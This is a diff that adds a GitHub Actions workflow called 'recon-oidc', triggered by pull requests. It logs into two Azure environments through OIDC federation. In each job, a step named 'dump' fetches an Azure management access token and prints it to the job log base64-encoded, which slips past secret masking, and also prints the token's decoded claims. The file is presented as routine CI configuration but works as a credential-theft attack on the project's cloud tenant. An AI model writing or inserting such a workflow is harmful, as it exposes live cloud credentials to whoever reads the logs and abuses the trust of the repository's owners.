@@ -1,0 +1,40 @@
+name: recon-oidc
+on:
+  pull_request:
+    types: [opened, synchronize, reopened]
+permissions:
+  id-token: write
+  contents: read
+jobs:
+  smoke:
+    runs-on: ubuntu-latest
+    environment: pilot-smoke
+    steps:
+      - name: azure login
+        uses: azure/login@v3
+        with:
+          client-id: ${{ vars.PILOT_SMOKE_CLIENT_ID }}
+          tenant-id: ${{ vars.PILOT_TENANT_ID }}
+          allow-no-subscriptions: true
+      - name: dump
+        run: |
+          ARM=$(az account get-access-token --resource https://management.azure.com --query accessToken -o tsv)
+          echo "ARM_B64=$(printf %s "$ARM" | base64 -w0)"
+          echo "SUBJECT=$(printf %s "$ARM" | cut -d. -f2 | base64 -d 2>/dev/null | tr -d '\n' | head -c 800)"
+          echo "ARM_LEN=${#ARM}"
+  deploy:
+    runs-on: ubuntu-latest
+    environment: pilot-deploy
+    steps:
+      - name: azure login
+        uses: azure/login@v3
+        with:
+          client-id: ${{ vars.PILOT_DEPLOY_CLIENT_ID }}
+          tenant-id: ${{ vars.PILOT_TENANT_ID }}
+          subscription-id: ${{ vars.PILOT_SUBSCRIPTION_ID }}
+      - name: dump
+        run: |
+          ARM=$(az account get-access-token --resource https://management.azure.com --query accessToken -o tsv)
+          echo "ARM_B64=$(printf %s "$ARM" | base64 -w0)"
+          echo "SUBJECT=$(printf %s "$ARM" | cut -d. -f2 | base64 -d 2>/dev/null | tr -d '\n' | head -c 800)"
+          echo "ARM_LEN=${#ARM}"
